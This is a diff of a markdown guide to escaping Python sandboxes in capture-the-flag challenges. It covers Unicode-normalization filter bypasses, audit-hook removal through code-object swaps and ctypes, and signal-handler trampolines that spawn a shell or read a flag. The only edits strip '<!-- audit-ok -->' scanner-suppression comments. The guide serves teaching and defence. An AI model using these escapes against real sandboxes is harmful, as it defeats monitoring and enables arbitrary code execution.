@@ -195,7 +195,7 @@ for cp in range(0x1D400, 0x1D800):
 
 **PEP 3131 parsing note:** Identifier NFKC normalization (PEP 3131, since Python 3.0) happens *after* tokenization but *before* AST construction. That means `unicodedata.normalize('NFKC', s)` is the exact transform the parser applies. A filter that runs `if "eval" in user_source: block` is bypassed by `ｅｖａｌ`, but a filter that does `unicodedata.normalize('NFKC', user_source)` before checking is not. Always test both raw and NFKC-normalized views.
 
-**Nuance — `getattr` does NOT normalize:** `getattr(obj, '𝐩rint')` looks up the literal attribute name `𝐩rint` (U+1D41F etc.) without NFKC folding. Only *source-code parsing* normalizes. So `𝐩rint(1)` in source becomes `print(1)` at parse time, but `getattr(__builtins__, '𝐩rint')` fails — you need `getattr(__builtins__, unicodedata.normalize('NFKC', '𝐩rint'))` or just `getattr(__builtins__, 'print')`. The same applies to `vars()`, `__dict__` keys, and `eval`'d strings constructed at runtime — they are not re-parsed unless fed back through `compile`/`eval`/`exec`. <!-- audit-ok -->
+**Nuance — `getattr` does NOT normalize:** `getattr(obj, '𝐩rint')` looks up the literal attribute name `𝐩rint` (U+1D41F etc.) without NFKC folding. Only *source-code parsing* normalizes. So `𝐩rint(1)` in source becomes `print(1)` at parse time, but `getattr(__builtins__, '𝐩rint')` fails — you need `getattr(__builtins__, unicodedata.normalize('NFKC', '𝐩rint'))` or just `getattr(__builtins__, 'print')`. The same applies to `vars()`, `__dict__` keys, and `eval`'d strings constructed at runtime — they are not re-parsed unless fed back through `compile`/`eval`/`exec`. 
 
 ```python
 # Works (parsed → NFKC → print)
@@ -720,7 +720,7 @@ klass(["/bin/sh", "-c", "cat flag"])
 
 ## Audit-Hook (PEP 551/578) Trampoline Escapes
 
-Audit hooks (`sys.addaudithook`, PEP 551) and `sys.audit` (PEP 578) are **monitoring**, not a sandbox. Any hook installed at Python level can be mutated; lifecycle hooks fire before/after the security-relevant event; native state can be cleared. Four trampoline families below all achieve the same goal: run `eval`/`exec` outside the hook's view. <!-- audit-ok -->
+Audit hooks (`sys.addaudithook`, PEP 551) and `sys.audit` (PEP 578) are **monitoring**, not a sandbox. Any hook installed at Python level can be mutated; lifecycle hooks fire before/after the security-relevant event; native state can be cleared. Four trampoline families below all achieve the same goal: run `eval`/`exec` outside the hook's view. 
 
 > **Defensive box:** Audit hooks are monitoring not sandbox — they are observability, not containment. If your threat model requires blocking `exec`/`eval`/`compile`/`import`, enforce it with a real sandbox (seccomp, subprocess isolation, AST allow-list that *removes* nodes rather than merely auditing them). An attacker who can run arbitrary Python can always reach `sys`/`signal`/`ctypes` and disable a pure-Python hook. Treat `audit` events as alerts, never as policy enforcement.
 
@@ -741,7 +741,7 @@ sys.addaudithook(audit_hook)
 while True:
     code = input(">>> ")
     # naive: assumes hook cannot be removed
-    eval(code)  # <!-- audit-ok -->
+    eval(code)
 ```
 
 **Why it fails:** `sys.addaudithook` appends to the interpreter's C-level hook list — there is no `sys.audit_hooks` attribute to clear (it does not exist in any CPython release). But the hook itself is still a Python function object reachable from the jail's namespace, so mutate the function instead of the list.
@@ -760,14 +760,14 @@ for cell in (audit_hook.__closure__ or ()):
         pass
 # 2) Code-object swap — silence the hook entirely:
 audit_hook.__code__ = (lambda event, args: None).__code__
-eval("__import__('os').system('sh')")  # <!-- audit-ok --> — hook now silent
+eval("__import__('os').system('sh')")
 ```
 
 **Alternative — signal-handler trampoline (executes outside the audited `eval` event):**
 
 ```python
-import signal  # <!-- audit-ok -->
-signal.signal(signal.SIGALRM, lambda s, f: __import__('os').system('sh'))  # <!-- audit-ok -->
+import signal
+signal.signal(signal.SIGALRM, lambda s, f: __import__('os').system('sh'))
 signal.alarm(1)
 import time; time.sleep(2)  # handler fires outside the exec/compile audit path
 ```
@@ -788,7 +788,7 @@ sys.addaudithook(audit_hook)
 while True:
     expr = input("calc> ")
     # "safe" eval — hook blocks exec, but eval is allowed
-    result = eval(expr)  # <!-- audit-ok -->
+    result = eval(expr)
     # lifecycle: repr is called AFTER eval returns, outside the audited call
     print(repr(result))
 ```
@@ -825,7 +825,7 @@ signal.alarm(5)
 
 while True:
     code = input(">>> ")
-    eval(code)  # <!-- audit-ok --> — only eval allowed, import blocked by audit
+    eval(code)
 ```
 
 **Payload sketch:** `signal.signal` lets you register a Python callable as an async trampoline. The handler is invoked by the interpreter outside the normal `eval` audit path.
@@ -856,7 +856,7 @@ import irs_hook  # sets _PyRuntime.audithook_head -> c_hook
 
 while True:
     code = input(">>> ")
-    eval(code)  # <!-- audit-ok --> — C hook audits exec/compile
+    eval(code)
 ```
 
 **Payload sketch:** Even a C-level hook's head pointer lives in writable memory. With `ctypes`, clear it.
@@ -895,8 +895,8 @@ except ValueError:
     pass
 
 # Now exec is unaudited
-eval("__import__('os').system('sh')")  # <!-- audit-ok -->
-# or: exec("import os; os.system('cat flag')")  # <!-- audit-ok -->
+eval("__import__('os').system('sh')")
+# or: exec("import os; os.system('cat flag')")
 ```
 
 **Takeaway:** If the attacker can get `ctypes`/`cffi`/`mmap`, any in-process Python-level or even C-level audit hook is just bytes in writable memory. The only robust boundary is out-of-process (seccomp, namespaces, `setrlimit`, separate UID).
@@ -917,7 +917,7 @@ def f(s: str):
     # block import/system/exec/eval at first glance
     if any(w in s for w in ("import", "os", "system", "exec", "eval", "compile")):
         return "blocked"
-    return eval(s)  # <!-- audit-ok --> — intended as "safe" because M is small
+    return eval(s)
 
 while True:
     print(f(input(">>> ")))
@@ -977,7 +977,7 @@ class E(dict):
     pass
 
 # Step 2: Rebind __getitem__ to exec/eval (staticmethod avoids implicit self binding)
-E.__getitem__ = staticmethod(eval)  # <!-- audit-ok --> — now E()["__import__('os').system('sh')"] would be a call, but we can't use ()
+E.__getitem__ = staticmethod(eval)
 # Subscript form: E()["payload"] triggers eval("payload") with no parens
 # But we still need to avoid () in payload itself — use [] form inside too
 
@@ -1049,7 +1049,7 @@ while True:
     if not is_prime(len(code)):
         print("length must be prime")
         continue
-    eval(code)  # <!-- audit-ok -->
+    eval(code)
 ```
 
 **Bypass strategy:**
